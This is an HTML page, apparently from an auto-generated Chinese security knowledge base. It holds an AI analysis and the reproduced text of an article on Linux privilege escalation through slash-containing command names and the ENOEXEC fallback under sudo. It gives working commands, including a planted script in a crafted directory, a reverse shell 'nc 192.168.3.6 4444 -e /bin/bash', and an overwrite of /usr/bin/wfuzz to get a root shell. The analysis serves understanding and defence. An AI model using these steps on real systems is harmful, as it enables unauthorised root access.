@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Linux 路径解析利用：通过含斜杠的命令名实现绕过 sudo 环境变量限制 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Linux 路径解析利用：通过含斜杠的命令名实现绕过 sudo 环境变量限制</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-09
+ · 作者：Sublarge · <a href="https://xz.aliyun.com/news/91086" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+本文是一篇 Linux 本地权限提升技术分析文章（原始标签为&#34;渗透测试&#34;），发布于 2026-01-09。文章揭示了一种利用 POSIX 标准行为绕过 sudo 环境变量隔离机制、将受限 sudo 用户提权至 root shell 的攻击手法。该技术并非新漏洞，而是 POSIX 标准数十年来的正常行为在特定场景下的精确利用，属于典型的提权链构造（对应 MITRE ATT&amp;CK 中滥用提权控制机制/Sudo 类手法）。
+
+攻击原理：
+1. POSIX 命令名解析铁律：命令名包含斜杠（/）时，shell 直接将其视为路径调用 execve，完全不搜索 $PATH；不含斜杠时才进行 PATH 搜索。
+2. ENOEXEC 回退机制：当 execve 找到目标文件且有执行权限，但文件非可执行格式（无 shebang、无 ELF 头）时返回 ENOEXEC，POSIX 规定 shell 必须将该文件当作 shell 脚本，用 shell 自身解释执行，即 execve(&#34;/bin/sh&#34;, [&#34;sh&#34;, &#34;abc/ef/g&#34;], env)。
+3. 相对路径解析起点：含斜杠的相对路径以当前工作目录为解析起点，而 sudo 的环境变量隔离（如 PATH 净化）无法约束该行为，因为整个过程根本不涉及 PATH 搜索，这正是&#34;绕过 sudo 环境变量限制&#34;的本质。
+4. 提权链条：sudo 允许执行的命令本身是文本文件（或可被覆盖为文本）→ sudo/shell 以 ENOEXEC 回退方式用 shell 解释执行 → 文件内容某行恰好构成含斜杠的相对路径命令名 → 在攻击者可控的当前目录下命中预置恶意脚本 → 以 root 权限执行。
+
+攻击详情：
+- 场景一：sudoers 配置 (ALL) NOPASSWD: /etc/passwd，将 /etc/passwd 加执行权限后，其首行内容（含斜杠）被当作相对路径命令名，攻击者在当前目录创建文件名完全等于该行内容的恶意脚本即可命中并提权。
+- 场景二：sudoers 配置 (ALL) NOPASSWD: /usr/bin/wfuzz，利用 wfuzz 输出中必然出现的 &#34;Requests/sec.: 0&#34; 行，攻击者预构造 Requests/&#39;sec.:&#39; 目录文件（内含反弹 shell 命令 nc 192.168.3.6 4444 -e /bin/bash），再通过 wfuzz 的 -f 参数将输出覆盖到 /usr/bin/wfuzz 本身，随后再次执行 sudo wfuzz 时成功反弹 root shell。
+- 实验验证：作者通过 strace -f -e execve 跟踪系统调用，清晰展示了 execve(&#34;abc/ef/g&#34;) 返回 ENOEXEC 后回退为 execve(&#34;/bin/sh&#34;, [&#34;/bin/sh&#34;, &#34;abc/ef/g&#34;]) 的完整过程，并提供了 asciinema 录像复现。
+
+攻击特征：
+- 非 PATH 劫持：与经典 PATH 劫持（. 在 PATH 中）本质不同——命令名必须含斜杠、完全不搜索 PATH、仅在当前工作目录查找、且是 POSIX 明确要求的标准行为，因此无法通过净化 PATH 防御。
+- 非漏洞利用：机制本身是标准行为而非漏洞，无 CVE 可修，难以通过补丁消除。
+- 触发条件三要素：sudo 受限命令 + 命令输出/内容可控（被 shell 解释执行）+ 当前目录可控，三者重合即形成精准提权链。
+- 精准命中与隐蔽性：利用 wfuzz 等工具输出中固定出现的字符串构造精确文件名，命中率高、难以检测。
+- 防御建议：需采用绝对路径执行、固定 cd 锁定工作目录、限制 sudoers 白名单命令的输出重定向能力等方式缓解。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:59:09</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">有没有想过，只给普通用户一条看似无害的权限：
+(ALL) NOPASSWD: /etc/passwd
+然后把
+/etc/passwd
+改成可执行权限，就能被提权到 root shell？
+更诡异的是：shell 居然会乖乖去执行当前目录下、文件名
+完全等于
+/etc/passwd
+第一行内容
+的恶意脚本。
+实操演示：
+https://asciinema.org/a/A9khgKn8WnMDwyKuh7Hus5q5a
+​
+很多人看到后直呼：“这不是当前目录劫持吗？shell 把 passwd 每一行当成命令路径去执行，但居然优先执行了当前目录的文件！”
+​
+并非如此。 这和 PATH 劫持没关系，它是 POSIX 对“命令名含斜杠”时的正常执行规则，在特定场景下产生了精确的“命中”效果。
+​
+下面用最直观的实验和系统调用跟踪，拆解这个“含斜杠命令名”陷阱的底层原理。
+极简复现实验
+# 在家目录操作
+cd ~
+
+# 1. 创建脚本，放在 /tmp（与运行目录不同）
+cat &gt; /tmp/pwn &lt;&lt; &#39;EOF&#39;
+abc/ef/g
+ddd
+EOF
+chmod +x /tmp/pwn
+
+# 2. 只在当前目录创建恶意脚本
+mkdir -p abc/ef
+echo &#39;echo pwned!&#39; &gt; abc/ef/g
+chmod +x abc/ef/g
+
+# 3. 执行脚本（注意：脚本在 /tmp，当前目录是 ~）
+strace -f -e execve zsh /tmp/pwn
+关键输出：
+[pid 159661] execve(&#34;/bin/sh&#34;, [&#34;/bin/sh&#34;, &#34;abc/ef/g&#34;], 0x55ce6d08d058 /* 65 vars */) = 0
+pwned!
+
+/tmp/pwn:2: command not found: ddd
+# 第二行 &#34;ddd&#34; 不含斜杠，走正常 PATH 搜索，一路 ENOENT，最终 command not found
+可以看到：
+第一行
+abc/ef/g
+被成功执行（打印 pwned!）
+第二行
+ddd
+失败（command not found）
+明明
+sudo
+执行命令时具有严格的环境变量隔离，为什么当前目录下的
+abc/ef/g
+能被命中并执行？
+​
+底层原理拆解
+1. 命令名解析
+shell 执行
+/tmp/pwn
+时逐行解析：
+第一行
+abc/ef/g
+（无空格）→ 被整体视为
+命令名
+。
+关键点：命令名包含斜杠 /
+2. POSIX 标准铁律：含斜杠的命令名直接当作路径执行
+所有 POSIX 兼容 shell 都遵守：
+命令名
+包含斜杠
+→ 视为路径，
+直接 execve
+，
+绝不搜索 $PATH
+。
+命令名
+不含斜杠
+→ 才去 $PATH 搜索。
+因此 shell 直接尝试：
+execve(&#34;abc/ef/g&#34;, [&#34;abc/ef/g&#34;], env)
+路径解析起点是
+当前工作目录
+（运行脚本时所在的 ~）。
+3. 第一次 execve 失败，返回 ENOEXEC
+内核在当前工作目录下查找
+abc/ef/g
+：
+找到了（我们预置的恶意脚本）
+有执行权限
+但它是纯文本（无 shebang、无 ELF 头）
+→ 无法直接运行 → 返回
+ENOEXEC
+4. 标准 fallback 机制触发
+POSIX 明确规定：
+如果 execve 返回 ENOEXEC，shell
+必须
+将该路径名当作一个 shell 脚本文件，用 shell 自身来解释执行它。
+于是 shell 启动新的 shell 实例（这里是
+/bin/sh
+），把原命令名作为待解释的脚本文件传给它：
+即：
+execve(&#34;/bin/sh&#34;, [&#34;sh&#34;, &#34;abc/ef/g&#34;], env)
+意思：请用 sh 解释执行名为
+abc/ef/g
+的脚本文件。
+5. 解释执行时，依然以当前工作目录为起点
+新启动的 sh 接到
+abc/ef/g
+（相对路径），仍以
+当前工作目录
+（~）为起点查找 → 找到 → 读取 → 执行 → 输出
+pwned!
+这和经典 PATH 劫持的区别
+特性
+经典 PATH 劫持（. 在 PATH 中）
+本文现象（相对路径脚本解释）
+命令名是否含 /
+不含（如
+ls
+）
+必须含 /（如
+abc/ef/g
+）
+是否搜索 $PATH
+是
+完全不搜索 $PATH
+触发条件
+无路径命令 + PATH 含 .
+含 / 路径 execve 失败且返回 ENOEXEC
+查找位置
+$PATH 中所有目录（顺序查找）
+仅在
+当前工作目录
+（相对路径起点）
+是否标准行为
+非标准，安全隐患，常被禁用
+POSIX 明确要求的标准行为
+防御方式
+移除 PATH 中的 .
+无法通过 PATH 防御，必须用绝对路径或固定 cd
+实际攻击场景
+假如我们给用户配置了sudo wfuzz的权限
+# sudo -l 显示
+(ALL) NOPASSWD: /usr/bin/wfuzz
+​
+攻击者便可以利用 wfuzz 输出中必然出现的这一行：
+Requests/sec.: 0
+构造目录结构：
+mkdir Requests
+echo &#39;nc 192.168.3.6 4444 -e /bin/bash&#39; &gt; Requests/&#39;sec.:&#39;
+chmod +x Requests/&#39;sec.:&#39;
+然后执行：
+sudo wfuzz -zlist,123 -u http://127.0.0.1/FUZZ -f /usr/bin/wfuzz
+把输出覆盖到wfuzz命令本身
+此时若再执行
+sudo wfuzz
+:
+成功反弹root shell！
+总结
+这个机制本身
+不是漏洞
+，而是 POSIX 标准几十年来一直存在的行为。
+但在 sudo + 脚本输出 + 当前目录可控 这三者重合的场景下，会产生
+非常精准、难以防御
+的提权链。
+希望这个拆解能帮大家更清楚地理解这个家族的利用手法。</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
